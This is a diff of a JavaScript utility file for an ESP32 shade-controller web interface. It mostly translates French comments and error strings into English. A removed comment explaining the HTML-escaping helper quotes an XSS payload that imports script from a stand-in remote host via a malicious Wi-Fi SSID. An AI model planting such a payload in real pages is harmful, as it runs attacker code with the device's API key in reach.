@@ -2,43 +2,19 @@
 // SPDX-FileCopyrightText: 2026 xkain <https://github.com/xkain>
 // Additional terms under AGPL-3.0 section 7(b): see LICENSE.ADDITIONAL-TERMS
 // =========================================================================
-// SECTION : APPUI LONG / RÉPÉTITION DE COMMANDE
+// SECTION: LONG PRESS / COMMAND REPEAT
 // =========================================================================
-// `mouseDown` est suivi au niveau document, par un unique état global plutôt que par bouton :
-// trois fonctions indépendantes (télécommande virtuelle, appairage, liaison de groupe) le lisent
-// mais une seule l'écrivait avant que ce patron centralise les écouteurs -- sans quoi la
-// répétition sur un bouton VR ou "Prog" en appairage ne fonctionnait pas, malgré
-// sendCommandRepeat/sendGroupRepeat déjà en place.
-//
-// ATTENTION : mouseup/touchend/touchcancel ne remontent ici que si le
-// relâchement a lieu SUR LA PAGE. Relâcher hors de la fenêtre (on enfonce un
-// bouton, on sort du navigateur, on lâche dehors) n'émet aucun de ces trois
-// évènements -- `mouseDown` resterait alors vrai et la boucle de répétition
-// continuerait à émettre des trames RTS indéfiniment. D'où les six signaux
-// supplémentaires ci-dessous, chacun pour un cas que les trois premiers laissent passer :
-//   - pointerup/pointercancel : stylet, et geste confisqué par le navigateur ;
-//   - mouseleave (document)   : le curseur quitte la fenêtre en cours d'appui ;
-//   - mousemove buttons === 0 : rattrapage, un relâchement manqué se révèle au
-//                               premier mouvement de retour sur la page ;
-//   - visibilitychange caché  : bascule d'onglet, arrière-plan mobile ;
-//   - blur fenêtre            : alt-tab.
-// Le blur est posé SANS capture, volontairement : avec capture les blur
-// d'éléments remontent jusqu'à window, et un simple clic sur un bouton (qui
-// fait perdre le focus au sélecteur) couperait la répétition.
-// Le mousemove ne relâche que si aucun bouton n'est enfoncé : un mouvement
-// pendant un appui légitime ne doit rien couper.
-// Seul le bouton PRIMAIRE arme la répétition : un mousedown non filtré part
-// aussi sur un clic droit ou molette, et le menu contextuel qui s'ouvre par
-// dessus retient le mouseup -- la boucle démarrait donc sur un geste qui
-// n'était pas une commande, puis tournait sans relâchement visible.
-//
-// POINTER_HOLD_MAX_MS est la dernière ligne de défense : aucun de ces signaux
-// n'est garanti si le navigateur se tait complètement, et ce qu'on pilote ici
-// est un ÉMETTEUR radio. 15 s est très large pour tous les usages réels --
-// l'appui long sur Prog en appairage se joue en 3 s.
-// Vrai pour un appui qui doit commander : bouton primaire, appui tactile
-// (TouchEvent n'a pas de `button` -- lui appliquer le test le bloquerait), ou
-// appel sans évènement (chemins tactiles qui invoquent le gestionnaire à vide).
+// One document-level `mouseDown` shared by every repeating button (virtual remote, pairing, group
+// linking). A missed release would keep the repeat loop sending RTS frames, and
+// mouseup/touchend/touchcancel only fire when the release happens on the page, hence the extra
+// signals: pointerup/pointercancel (stylus, gesture taken by the browser), mouseleave (cursor
+// leaves the window), mousemove with buttons === 0 (catches a missed release), hidden tab, and
+// window blur (alt-tab). blur is registered WITHOUT capture: with capture, element blurs reach
+// window and a plain click on a button would stop the repeat.
+// Only the primary button arms the repeat: a right click opens a context menu that swallows the
+// mouseup. POINTER_HOLD_MAX_MS is the last resort if the browser sends nothing at all (pairing
+// hold on Prog takes 3 s).
+// No event, or a TouchEvent (it has no `button`), counts as a primary press.
 const isPrimaryPress = (evt) => !evt || typeof evt.button !== 'number' || evt.button === 0;
 var mouseDown = false;
 const POINTER_HOLD_MAX_MS = 15000;
@@ -66,11 +42,7 @@ let deviceUptimeSeconds = 0;
 let netUptimeSeconds = 0;
 let uptimeInterval = null;
 
-// Logger centralisé : debug/info ne s'affichent que si l'utilisateur a activé "Logs de debug"
-// (Système > Firmware). warn/error restent toujours visibles : ce sont de vrais problèmes
-// techniques (fichier de langue manquant, déconnexion socket, requête API en échec...) qu'on
-// veut voir même sans avoir activé le mode debug. Synchronisé via logger.setDebugEnabled()
-// dans general.loadGeneral() et general.setGeneral().
+// debug/info are printed only when the `enableDebugLogs` setting is on; warn/error always are.
 const logger = {
     _debugEnabled: false,
     setDebugEnabled(enabled) { this._debugEnabled = !!enabled; },
@@ -80,11 +52,8 @@ const logger = {
     error(...args) { console.error(...args); }
 };
 
-// N clics rapprochés (fenêtre glissante de 2 s) sur une cible déclenchent `action` :
-// soit un nom de classe à poser sur <body>, soit une fonction appelée telle quelle.
-// Le sélecteur peut viser PLUSIEURS éléments -- ils partagent alors un unique
-// compteur, ce qui permet de câbler d'un même appel deux ancrages équivalents dont
-// un seul est visible à la fois selon la largeur de fenêtre.
+// `action` is a class name added to <body>, or a function. Elements matched by the selector share
+// one counter, so two equivalent anchors (only one visible at a given width) can be wired at once.
 function initMultiClickToggle(triggerSelector, action, requiredClicks = 3) {
     const triggers = document.querySelectorAll(triggerSelector);
     if (!triggers.length) return;
@@ -94,7 +63,7 @@ function initMultiClickToggle(triggerSelector, action, requiredClicks = 3) {
     const fire = typeof action === 'function' ? action : () => {
         document.body.classList.add(action);
         if (typeof ui?.toast === 'function') {
-            ui.toast("Mode avancé débloqué.");
+            ui.toast(tr('MSG_ADVANCED_UNLOCKED'));
         }
     };
 
@@ -113,51 +82,28 @@ function initMultiClickToggle(triggerSelector, action, requiredClicks = 3) {
 }
 
 
-// Contrat : tr() ne renvoie JAMAIS de valeur fausse pour une clé non vide -- à défaut de
-// traduction dans la langue active puis dans la langue embarquée, elle renvoie la clé elle-même.
-// Un `tr(x) || x` ou un `tr('CLE') || 'texte en dur'` est donc toujours mort : le second membre
-// ne peut pas s'évaluer. Pour un vrai repli, tester l'absence en amont (LANG[id] === undefined).
+// tr() never returns a falsy value for a non-empty key: it returns the key itself, so
+// `tr(k) || 'text'` never reaches the right-hand side. Use trOr() for a real fallback.
 window.tr = function(id) {
     if (LANG && LANG[id]) return LANG[id];
     if (LANG_FALLBACK && LANG_FALLBACK[id]) return LANG_FALLBACK[id];
     return id;
 };
-// Variante de tr() pour les RARES écrans qui peuvent s'afficher sans dictionnaire : loadLang()
-// retombe sur un repli à deux entrées quand /lang échoue (503 pendant un git.lockFS, c.-à-d.
-// installation de langue ou OTA). tr() renverrait alors le nom de la clé à l'écran. Comme un
-// `tr(k) || fallback` ne peut pas fonctionner -- tr() ne renvoie jamais de valeur fausse, cf. son
-// contrat ci-dessus -- le seul repli valide est ce test de présence explicite.
-// À n'utiliser QUE là où l'absence de dictionnaire est réellement possible : partout ailleurs,
-// tr() nu est correct et un repli en dur ne ferait que dupliquer la locale.
+// Only for the few screens that can show up with no dictionary (/lang answers 503 while git.lockFS
+// is held: language install or OTA). Everywhere else plain tr() is right.
 window.trOr = function(id, fallback) {
     const v = tr(id);
     return v === id ? fallback : v;
 };
-// Échappe une chaîne pour un usage sûr comme VALEUR d'attribut HTML délimitée par des guillemets
-// doubles (ex: data-tooltip-text="..." injecté dans un template littéral) : seuls & et " doivent
-// l'être dans ce contexte, < et > restent lisibles tels quels une fois l'attribut relu via
-// getAttribute(). Utilisé par les tooltips d'aide (cf. bindAppTooltips() dans 20-shell.js) dont le
-// contenu peut inclure du HTML simple (<br>, <b>, <i>) issu des chaînes de traduction.
+// For a double-quoted attribute value only. < and > are left as is on purpose: help tooltips
+// (bindAppTooltips) read the attribute back and render the <br>/<b>/<i> of translated strings.
 window.escAttr = function(str) {
     return String(str).replace(/&/g, '&amp;').replace(/"/g, '&quot;');
 };
-// Échappe une chaîne pour un usage sûr dans du HTML construit par template littéral, que ce soit
-// comme TEXTE ou comme valeur d'attribut entre guillemets. À appliquer à TOUTE donnée qui ne vient
-// pas des locales : noms d'équipement/pièce/groupe, SSID et BSSID relevés au scan, noms de release
-// GitHub, nom d'hôte.
-//
-// POURQUOI. Il n'existait aucun assainisseur de ce genre dans le front-end, et une bonne trentaine
-// de sites injectaient ces valeurs telles quelles via innerHTML. Le vecteur le plus sérieux n'est
-// pas le nom d'un équipement (il faut déjà être authentifié pour le poser) mais le SSID : c'est une
-// chaîne de 32 octets entièrement contrôlée par un TIERS -- n'importe quel point d'accès à portée --
-// affichée dès qu'on ouvre l'écran Wi-Fi. `<svg onload=import('//x.yz')>` y tient. La CSP du
-// document autorise script-src 'unsafe-inline' (elle doit couvrir les onclick= et le script de
-// thème), elle ne bloque donc rien ici, et le code s'exécuterait dans l'origine du boîtier avec
-// security.apiKey à portée.
-//
-// ATTENTION AU CHEMIN RETOUR : partout où une valeur échappée est ensuite RELUE depuis le DOM,
-// lire .textContent et non .innerHTML -- ce dernier rendrait l'entité (`&amp;`) au lieu du
-// caractère, et un SSID contenant `&` deviendrait irrejoignable.
+// Apply to ANY value that does not come from the locales (names, scanned SSIDs, hostnames...).
+// A scanned SSID is chosen by any nearby access point, and the CSP allows 'unsafe-inline', so
+// nothing else would stop injected script from running with security.apiKey in reach.
+// Read an escaped value back with .textContent, not .innerHTML, or `&` comes back as `&amp;`.
 window.escHtml = function(str) {
     return String(str ?? '').replace(/[&<>"']/g, c =>
         ({ '&': '&amp;', '<': '&lt;', '>': '&gt;', '"': '&quot;', "'": '&#39;' })[c]);
@@ -181,16 +127,9 @@ const translator = {
             el.textContent = text;
         }
     },
-    // tr-accent="<sous-chaîne>" : enveloppe la fin de la chaîne traduite, À PARTIR de cette
-    // sous-chaîne, dans un <span class="tr-accent"> que la feuille de style peut peindre à part.
-    // Sert au titre de l'écran d'accueil, où "Bienvenue sur" et le nom du produit n'ont pas la
-    // même couleur -- sans avoir à scinder la clé de traduction en deux, ce qu'aucune locale ne
-    // permettrait proprement : la ponctuation finale diffère d'une langue à l'autre (" !" en
-    // français, "!" ailleurs) et l'espagnol ouvre par "¡". Découper "à partir de" plutôt que
-    // "exactement" règle les trois cas d'un coup.
-    // Repli silencieux sur le texte brut si la sous-chaîne est absente : une traduction qui
-    // écrirait le nom autrement perd la couleur, elle n'affiche pas de balisage de travers.
-    // append() et non innerHTML : le texte traduit n'est jamais interprété comme du HTML.
+    // tr-accent="<substring>": wraps the translated text FROM that substring to the end in a
+    // span.tr-accent. Splitting the key instead would break on per-language punctuation (" !",
+    // "!", a leading Spanish inverted mark). Substring not found: plain text.
     translateAccented(el, text) {
         const mark = el.getAttribute('tr-accent');
         const at = mark ? text.indexOf(mark) : -1;
@@ -235,12 +174,8 @@ function loadLang(callback) {
     .then(r => r.json())
     .then(dict => {
         LANG = dict;
-        // Filet de rattrapage : la langue active peut être un pack téléchargé depuis une release
-        // ANTÉRIEURE aux clés introduites depuis (les packs vivent hors du firmware, cf.
-        // GitUpdater::downloadLangFile). Sans repli, ces clés s'affichaient telles quelles à
-        // l'écran ("WAIT_MSG_LANG_CATALOG"). La langue embarquée, elle, est toujours livrée avec
-        // ce bundle donc toujours à jour : elle sert de secours clé par clé.
-        // Le serveur répond 204 quand la langue active EST déjà l'embarquée : rien à charger.
+        // A downloaded pack can be older than this UI and miss keys: the built-in language,
+        // always in step with the UI, fills them in. 204 = the active language is the built-in one.
         return fetch(baseUrl + '/langDefault')
             .then(r => (r.ok && r.status !== 204) ? r.json() : null)
             .then(d => { if (d) LANG_FALLBACK = d; })
@@ -252,7 +187,7 @@ function loadLang(callback) {
     })
     .catch(err => {
         logger.error("Failed to load language file, falling back to defaults", err);
-        LANG = { "BT_LOGIN": "Login", "NO_ROOM": "Sans pièce" };
+        LANG = { "BT_LOGIN": "Login", "NO_ROOM": "No room" };
         translator.init();
         finishLoad(callback);
     });
@@ -269,15 +204,9 @@ function finishLoad(callback) {
     waitLoad = null;
     if (callback) callback();
 }
-// Détection de la langue navigateur vs langue active (Phase 3 i18n) : propose discrètement le
-// téléchargement d'une langue reconnue par le manifeste, ni active ni déjà installée. Ne
-// s'exécute qu'une fois par chargement de page (langSuggestionChecked) ; si l'authentification
-// est requise et pas encore effective, diffère la vérification jusqu'à l'évènement 'afterlogin'
-// (cf. Security.login()) puisque /downloadLang exige une session authentifiée.
 let _langManifestCache = null;
-// Tente d'abord le manifeste local (même origine, embarqué sur l'ESP32 -- toujours joignable,
-// y compris en mode AP/hotspot sans accès Internet) avant de retomber sur GitHub, qui reste la
-// source de vérité pour les langues ajoutées après la dernière mise à jour firmware.
+// The device's own manifest first (reachable in AP mode with no Internet), then GitHub for
+// languages added after this firmware.
 function loadLangManifest() {
     if (_langManifestCache) return Promise.resolve(_langManifestCache);
     return fetch(baseUrl + '/manifest.json')
@@ -289,50 +218,35 @@ function loadLangManifest() {
         .catch(err => { logger.error('Failed to load language manifest:', err); return null; })
     );
 }
-// Libellé affichable d'un code langue, SANS jamais retomber sur un nom de clé de traduction
-// (tr() renverrait sinon la clé brute, ex: "GENERAL_OPT_DE" au lieu de "Deutsch").
-// Le manifeste porte déjà le nom natif de chaque langue et vient de l'application (toujours
-// présent, cf. build_data_image.py), avec repli GitHub et mise en cache : on lit ce cache de
-// façon synchrone, et à défaut on affiche le code en majuscules -- dégradé lisible ("DE"), jamais
-// un nom de clé.
+// Synchronous: reads the cached manifest, else shows the code in upper case ("DE"), never a raw
+// locale key.
 window.langLabel = function(code) {
     if (!code) return '';
     const native = _langManifestCache && _langManifestCache.langs
         && _langManifestCache.langs[code] && _langManifestCache.langs[code].native;
     return native || String(code).toUpperCase();
 };
-// Phase 5 i18n : détecte la langue active mais absente du filesystem -- après un effacement
-// (réinstallation USB, réinitialisation des langues), jamais plus après une mise à jour, qui
-// n'écrit que l'application.
-// settings.language (NVS, partition distincte) continue de pointer sur ce code, alors que
-// handleLang() est déjà tombé en repli silencieux sur l'anglais -- sans explication pour
-// l'utilisateur. Prioritaire sur la suggestion de langue navigateur (Phase 3) : on ne les
-// affiche jamais toutes les deux à la fois, un vrai problème passe avant une simple suggestion.
-// Confirmation "one-shot" qu'une langue mise en attente (mode AP, cf. General.setPendingLang())
-// vient d'être appliquée (relayée par un navigateur, cf. ci-dessous) -- ce n'est PAS l'évènement socket
-// langDownloadComplete qui s'en charge ici (rien ne garantit qu'un navigateur soit resté ouvert
-// entre la mise en attente et la résolution, potentiellement des heures plus tard) : on compare
-// simplement, à chaque chargement de page, le code surveillé dans localStorage à l'état renvoyé
-// par /loginContext -- déjà à jour pour CE chargement puisque settings.language est modifié
-// directement côté firmware avant toute notification.
+// A language queued in AP mode (General.setPendingLang()) is confirmed by comparing, at page load,
+// the code kept in localStorage with /loginContext: no browser may have stayed open to receive the
+// langDownloadComplete socket event.
 let pendingLangAppliedChecked = false;
 function checkPendingLangApplied(activeLang, pendingLang) {
     if (pendingLangAppliedChecked) return;
     pendingLangAppliedChecked = true;
-    // Le boîtier ne résout plus lui-même la langue en attente (plus de client TLS) : le premier
-    // navigateur qui se connecte hors mode AP la relaie. Le succès passe par /setLang, qui vide
-    // pendingLang côté firmware, puis recharge la page -- d'où le toast de confirmation ci-dessous
-    // au chargement suivant.
+    // The device has no TLS client: the first browser outside AP mode relays the pending language.
+    // Success goes through /setLang and a reload, and the toast below shows on the next load.
     if (pendingLang && !isApMode && typeof general !== 'undefined') {
         general.relayLangDownload(pendingLang);
         return;
     }
     const watched = localStorage.getItem('pendingLangWatch');
     if (!watched) return;
-    if (pendingLang) return; // toujours en file d'attente, on garde le repère pour la prochaine visite
+    if (pendingLang) return;
     localStorage.removeItem('pendingLangWatch');
     if (activeLang === watched && typeof general !== 'undefined') general.showLangAppliedToast(watched);
 }
+// Active language missing from LittleFS (after an erase): settings.language still names it while
+// /lang silently serves the factory language. Shown instead of the browser language suggestion.
 let activeLangAvailabilityChecked = false;
 function checkActiveLangAvailability(activeLang) {
     if (activeLangAvailabilityChecked) return;
@@ -354,10 +268,7 @@ let langSuggestionChecked = false;
 function checkBrowserLangSuggestion(activeLang) {
     if (langSuggestionChecked) return;
     if (typeof security !== 'undefined' && security.type !== 0 && !security.authenticated) return;
-    // Jamais en mode hotspot : l'ESP32 n'y a aucune route Internet, donc aucune langue ne peut
-    // être installée à ce moment-là -- proposer le téléchargement n'y mènerait qu'à un échec ou à
-    // une mise en attente invisible. La suggestion est donc réservée au réseau local, une fois que
-    // l'appareil peut réellement aller chercher le fichier (cf. showBrowserLangPrompt()).
+    // Never in AP mode: no language can be installed from there.
     if (isApMode) return;
     langSuggestionChecked = true;
 
@@ -370,28 +281,21 @@ function checkBrowserLangSuggestion(activeLang) {
         deviceFetch('/getInstalledLangs').catch(() => [])
     ])
     .then(([manifest, installed]) => {
-        if (!manifest || !manifest.langs || !manifest.langs[browserLang]) return; // langue inconnue du projet
-        if (installed.includes(browserLang)) return; // déjà installée (juste pas active)
+        if (!manifest || !manifest.langs || !manifest.langs[browserLang]) return;
+        if (installed.includes(browserLang)) return;
         if (typeof general !== 'undefined') general.showBrowserLangPrompt(browserLang, manifest.langs[browserLang]);
     })
     .catch(err => logger.error('Failed to check browser language suggestion:', err));
 }
-// --- Relais navigateur (Phase 4 i18n) : en mode AP, l'ESP32 n'a aucune route Internet, donc
-// /downloadLang échouerait systématiquement. Si le navigateur du client a sa propre connectivité
-// (4G/5G en parallèle du WiFi de config, cas fréquent sur smartphone -- jamais garanti sur PC),
-// on récupère ici le JSON brut depuis raw.githubusercontent.com (CORS ouvert, contrairement aux
-// assets de release qui eux ne le sont pas -- vérifié), on le compresse en gzip côté client
-// (CompressionStream, cf. support navigateur), puis on le pousse vers /uploadLang. ---
+// Browser relay: the device cannot reach the Internet, so the browser fetches the JSON from
+// raw.githubusercontent.com (CORS allowed, unlike release assets), gzips it and posts it to
+// /uploadLang.
 async function gzipCompress(text) {
     const stream = new Blob([text]).stream().pipeThrough(new CompressionStream('gzip'));
     return await new Response(stream).blob();
 }
-// Verrouille la récupération du CONTENU d'une langue sur le tag exact du firmware en cours
-// (window.__fwVersionTag, capturé depuis /loginContext) : sans ça, un firmware resté sur une
-// ancienne version relaierait le contenu le plus récent de `main`, qui peut avoir évolué
-// (nouvelles clés, libellés modifiés) et diverger de ce que ce firmware attend. Repli sur `main`
-// uniquement si le tag n'a pas (encore) ce fichier -- ex: langue ajoutée après cette release --
-// ou si aucun tag n'est connu (contexte de dev).
+// Pinned to the running firmware's tag (window.__fwVersionTag) so an older firmware does not get
+// newer keys and labels from `main`. `main` only when the tag lacks the file or no tag is known.
 async function fetchGithubRawContent(path) {
     const tag = window.__fwVersionTag;
     if (tag) {
@@ -405,36 +309,32 @@ async function fetchGithubRawContent(path) {
     if (!r2.ok) throw new Error('HTTP ' + r2.status);
     return r2.text();
 }
-// Chaque étape lève une erreur distincte (au lieu de retourner silencieusement false) : le stade
-// exact de l'échec est sinon impossible à distinguer depuis le message générique affiché à
-// l'utilisateur -- indispensable pour diagnostiquer, par ex., un mobile dont le WiFi n'a pas basculé
-// vers les données cellulaires pour ce trafic (fetchGithubRawContent) plutôt qu'un souci côté ESP32.
+// One error per stage: the message is appended to the user-facing error, the only way to tell
+// "no Internet on this phone" from a device-side failure. The `github-fetch-failed` prefix is
+// tested by general.relayLangDownload().
 async function relayLangViaBrowser(code) {
     if (typeof CompressionStream === 'undefined') {
-        throw new Error('unsupported: CompressionStream API absente de ce navigateur');
+        throw new Error('unsupported: CompressionStream API not available in this browser');
     }
     const manifest = await loadLangManifest();
     if (!manifest) {
-        throw new Error('manifest-fetch-failed: pas de route Internet vers raw.githubusercontent.com depuis cet appareil');
+        throw new Error('manifest-fetch-failed: no Internet route to raw.githubusercontent.com from this device');
     }
     const info = manifest.langs && manifest.langs[code];
     if (!info || !info.path) {
-        throw new Error('unknown-language: ' + code + ' absent du manifeste');
+        throw new Error('unknown-language: ' + code + ' not in the manifest');
     }
 
     let text;
     try {
         text = await fetchGithubRawContent(info.path);
     } catch (err) {
-        throw new Error('github-fetch-failed: pas de route Internet vers raw.githubusercontent.com depuis cet appareil (' + err.message + ')');
+        throw new Error('github-fetch-failed: no Internet route to raw.githubusercontent.com from this device (' + err.message + ')');
     }
 
     const gzBlob = await gzipCompress(text);
     await uploadLangGzBlob(code, gzBlob);
 }
-// Étape finale, partagée par le relais automatique (relayLangViaBrowser) et l'import manuel
-// (importLangFileManually, fallback quand raw.githubusercontent.com est réellement injoignable
-// depuis cet appareil) : pousse le contenu déjà gzippé vers /uploadLang.
 async function uploadLangGzBlob(code, gzBlob) {
     const fd = new FormData();
     fd.append('file', gzBlob, code + '.json.gz');
@@ -442,7 +342,7 @@ async function uploadLangGzBlob(code, gzBlob) {
     try {
         upResp = await fetch(baseUrl + '/uploadLang?code=' + code, { method: 'POST', body: fd, headers: { apikey: security.apiKey || '' } });
     } catch (err) {
-        throw new Error('upload-failed: ESP32 injoignable depuis ce navigateur (' + err.message + ')');
+        throw new Error('upload-failed: device unreachable from this browser (' + err.message + ')');
     }
     if (upResp.status === 409) {
         const err = new Error(tr('ERR_LANG_NO_SPACE'));
@@ -459,41 +359,34 @@ async function uploadLangGzBlob(code, gzBlob) {
         throw new Error('upload-rejected: ' + (json.error || json.desc || ('HTTP ' + upResp.status)));
     }
 }
-// Fallback ultime (Phase 7 i18n) quand ni l'ESP32 (mode AP, sans Internet) ni le navigateur du
-// client (relayLangViaBrowser, cf. github-fetch-failed) ne peuvent joindre raw.githubusercontent.com :
-// l'utilisateur récupère le fichier de langue avec un AUTRE appareil/onglet ayant Internet, puis
-// l'importe ici directement depuis le stockage local -- ne dépend d'aucune route réseau. Le fichier
-// récupéré (ex: asset de release GitHub, cf. GitOTA.cpp) est le plus souvent déjà un .json.gz --
-// on détecte ce cas à l'en-tête magique gzip (0x1F 0x8B, comme le fait /uploadLang côté firmware,
-// cf. WebI18n.cpp::handleUploadLang) plutôt que sur l'extension du fichier, qui peut avoir été
-// renommée. Un fichier déjà gzippé n'est PAS recompressé (un double-gzip serait rejeté par ce même
-// contrôle d'en-tête côté firmware) ; on se contente de vérifier que son contenu décompressé est un
-// JSON valide avant de le pousser tel quel.
+// Last resort when neither the device nor the browser can reach GitHub: a file fetched elsewhere.
+// gzip is detected by its magic bytes, not the extension, and sent as is: /uploadLang checks the
+// same header and would reject a double gzip.
 async function importLangFileManually(code, file) {
     let buf;
     try {
         buf = await file.arrayBuffer();
     } catch (err) {
-        throw new Error('read-failed: impossible de lire le fichier sélectionné (' + err.message + ')');
+        throw new Error('read-failed: cannot read the selected file (' + err.message + ')');
     }
     const bytes = new Uint8Array(buf);
     const isGzip = bytes.length >= 2 && bytes[0] === 0x1F && bytes[1] === 0x8B;
 
     if (isGzip) {
         if (typeof DecompressionStream === 'undefined') {
-            throw new Error('unsupported: DecompressionStream API absente de ce navigateur, impossible de valider ce fichier .gz');
+            throw new Error('unsupported: DecompressionStream API not available in this browser, cannot check this .gz file');
         }
         let text;
         try {
             const ds = new Blob([bytes]).stream().pipeThrough(new DecompressionStream('gzip'));
             text = await new Response(ds).text();
         } catch (err) {
-            throw new Error('invalid-gzip: le fichier .gz sélectionné est corrompu ou illisible (' + err.message + ')');
+            throw new Error('invalid-gzip: the selected .gz file is corrupt or unreadable (' + err.message + ')');
         }
         try {
             JSON.parse(text);
         } catch (err) {
-            throw new Error('invalid-json: le fichier .gz sélectionné ne contient pas un JSON valide');
+            throw new Error('invalid-json: the selected .gz file does not contain valid JSON');
         }
         await uploadLangGzBlob(code, new Blob([bytes]));
         return;
@@ -503,20 +396,17 @@ async function importLangFileManually(code, file) {
     try {
         text = new TextDecoder('utf-8').decode(bytes);
     } catch (err) {
-        throw new Error('read-failed: impossible de lire le fichier sélectionné (' + err.message + ')');
+        throw new Error('read-failed: cannot read the selected file (' + err.message + ')');
     }
     try {
         JSON.parse(text);
     } catch (err) {
-        throw new Error('invalid-json: le fichier sélectionné n\'est pas un JSON valide');
+        throw new Error('invalid-json: the selected file is not valid JSON');
     }
     const gzBlob = await gzipCompress(text);
     await uploadLangGzBlob(code, gzBlob);
 }
-// Relabellise la ligne "Réseau" de la pop-up uptime (toutes ses occurrences : tooltip desktop,
-// tooltip mobile, panneau Firmware) selon l'interface réellement active transmise par le firmware.
-// mode attendu : "ap" | "eth" | "wifi" (cf. WebAuth::handleLoginContext) -- "wifi" par défaut si
-// absent, pour rester correct sur un firmware plus ancien qui n'enverrait pas encore netMode.
+// mode: netMode of /loginContext, "ap" | "eth" | "wifi".
 function updateNetUptimeLabel(mode) {
     const key = mode === 'ap' ? 'TOPBAR_NET_AP' : mode === 'eth' ? 'TOPBAR_NET_ETH' : 'TOPBAR_NET_WIFI';
     const text = tr(key);
@@ -575,12 +465,10 @@ var errors = [
     { code: -10, key: 'ERR_PIN_TRANSCEIVER' },
     { code: -11, key: 'ERR_PIN_ETHERNET' },
     { code: -12, key: 'ERR_PIN_MOTOR' },
-    // -13 et -14 manquaient : serviceError() repliait sur « Unspecified error ». L'interface attrape
-    // d'ordinaire -14 avant l'envoi (remoteAddressOwner) ; ici c'est le client REST direct.
+    // The UI usually catches -14 before sending (remoteAddressOwner): this entry is for direct REST calls.
     { code: -13, key: 'ERR_PIN_UNUSABLE' },
     { code: -14, key: 'ERR_REMOTE_ADDRESS_IN_USE' },
-    // Télécommandes écoutées (SomfyShadeController::linkListener). -14 y sert aussi : adresse
-    // propre d'un équipement ou d'un groupe.
+    // SomfyShadeController::linkListener, which also returns -14 for an equipment or group address.
     { code: -15, key: 'ERR_LISTENER_ADDRESS' },
     { code: -16, key: 'ERR_LISTENER_FULL' },
     { code: -17, key: 'ERR_LISTENER_REPEATER' },
@@ -619,9 +507,7 @@ document.oncontextmenu = (event) => {
         event.preventDefault(); event.stopPropagation(); return false;
     }
 };
-// Utilisé par UIBinder.parseValue()/toElement() (cf. 30-ui-binder.js, cas 'time' -- non
-// atteignable avec le HTML actuel, aucun data-fmttype/datatype="time" en usage, mais appelé sur
-// un vrai Date sans garde-fou : absent jusqu'ici, chaque appel levait un TypeError.
+// Used by the 'time' case of UIBinder.parseValue()/toElement().
 Date.prototype.addMinutes = function (minutes) {
     this.setMinutes(this.getMinutes() + minutes);
     return this;
@@ -717,12 +603,8 @@ Number.prototype.fmt = function (format, empty) {
     if (rd.length === 0 && rw.length === 0) return '';
     return pfx + rw + rd + sfx;
 };
-// Port JS de SunCalc::calculate() (src/SunCalc.cpp) -- même algorithme NOAA (jour julien, position
-// solaire moyenne + équation du centre, équation du temps, angle horaire à 90.833° pour le lever/
-// coucher "civil"), pour permettre un aperçu instantané côté navigateur sans aller-retour serveur.
-// Les deux copies doivent rester en phase : toute correction du calcul y est appliquée des deux
-// côtés. Retourne {sunriseUtcMinutes, sunsetUtcMinutes} (minutes UTC depuis minuit) ou null en cas
-// de nuit/jour polaire ce jour-là (cf. cosH hors [-1, 1] dans la version C++).
+// Port of SunCalc::calculate() (src/SunCalc.cpp): any fix must be made in both copies.
+// Returns UTC minutes since midnight, or null on a polar night or day.
 function computeSunUtcMinutes(lat, lon, date) {
     const rad = d => d * Math.PI / 180;
     const deg = r => r * 180 / Math.PI;
@@ -764,22 +646,12 @@ function computeSunUtcMinutes(lat, lon, date) {
     const solarNoon = 720.0 - 4.0 * lon - eot;
     return { sunriseUtcMinutes: solarNoon - 4.0 * ha, sunsetUtcMinutes: solarNoon + 4.0 * ha };
 }
-/**
- * Convertit des minutes UTC (depuis minuit) en heure locale, dans le format 12h/24h actif sur
- * l'appareil (résolu par le navigateur, pas de réglage dédié côté appli).
- * @param {number} utcMinutes
- * @returns {string} Exemple: "6:42 AM" ou "06:42" selon la locale du navigateur.
- */
 function formatSunTime(utcMinutes) {
     if (utcMinutes === undefined || utcMinutes === null || isNaN(utcMinutes)) return '--:--';
 
     const now = new Date();
-    // Arrondi à la seconde la plus proche PUIS troncature à la minute (comme SunCalc::toEpoch() +
-    // localtime_r() côté C++, cf. Schedule.cpp) -- PAS un simple arrondi à la minute la plus proche
-    // : ce dernier affichait une minute en avance sur ce que déclenche réellement le firmware dès
-    // que la seconde exacte du lever/coucher dépassait :30 (observé en test réel : "06:55" affiché
-    // ici, "lever=06:54" dans le log firmware, déclenchement à l'heure du firmware -- donc 1 min
-    // "en retard" par rapport à ce que l'utilisateur attendait).
+    // Round to the second THEN truncate to the minute, like SunCalc::toEpoch() + localtime_r() in
+    // the firmware: rounding to the nearest minute would show one minute later than the trigger.
     const totalSeconds = Math.round(utcMinutes * 60);
     const flooredMinutes = Math.floor(totalSeconds / 60);
     const utcDate = new Date(Date.UTC(
@@ -792,9 +664,7 @@ function formatSunTime(utcMinutes) {
 
     return utcDate.toLocaleTimeString([], { hour: '2-digit', minute: '2-digit' });
 }
-// Comme formatSunTime() mais renvoie les minutes locales depuis minuit (0-1439) au lieu d'une
-// chaîne déjà formatée -- nécessaire pour pouvoir additionner un sunOffset avant affichage (cf.
-// renderScheduleBadges).
+// Same rounding as formatSunTime(), as local minutes so a sunOffset can be added before display.
 function sunUtcMinutesToLocal(utcMinutes) {
     if (utcMinutes === undefined || utcMinutes === null || isNaN(utcMinutes)) return null;
     const now = new Date();
@@ -803,8 +673,6 @@ function sunUtcMinutesToLocal(utcMinutes) {
     const utcDate = new Date(Date.UTC(now.getFullYear(), now.getMonth(), now.getDate(), 0, flooredMinutes));
     return utcDate.getHours() * 60 + utcDate.getMinutes();
 }
-// Formate des minutes locales depuis minuit (déjà calculées/décalées) en {main, ampm}, dans le
-// format 12h/24h actif sur l'appareil -- ampm reste vide en 24h (aucun token "dayPeriod" produit).
 function formatMinutesOfDay(totalMinutes) {
     if (totalMinutes === null || totalMinutes === undefined || isNaN(totalMinutes)) return { main: '--:--', ampm: '' };
     totalMinutes = ((totalMinutes % 1440) + 1440) % 1440;
@@ -819,9 +687,7 @@ function formatMinutesOfDay(totalMinutes) {
     });
     return { main: `${hour}:${minute}`, ampm };
 }
-// Mêmes bits que le SwitchBig jours de ScheduleOverlay (dayBtn) : bit0=Dimanche ... bit6=Samedi,
-// aligné sur tm_wday -- affiché Lundi -> Dimanche. Partagé entre renderScheduleBadges et
-// setScheduleList (cf. Somfy.prototype), pour les cartes de planning des deux pages.
+// bit0 = Sunday ... bit6 = Saturday (tm_wday), listed Monday first.
 const SCHEDULE_DAY_DEFS = [
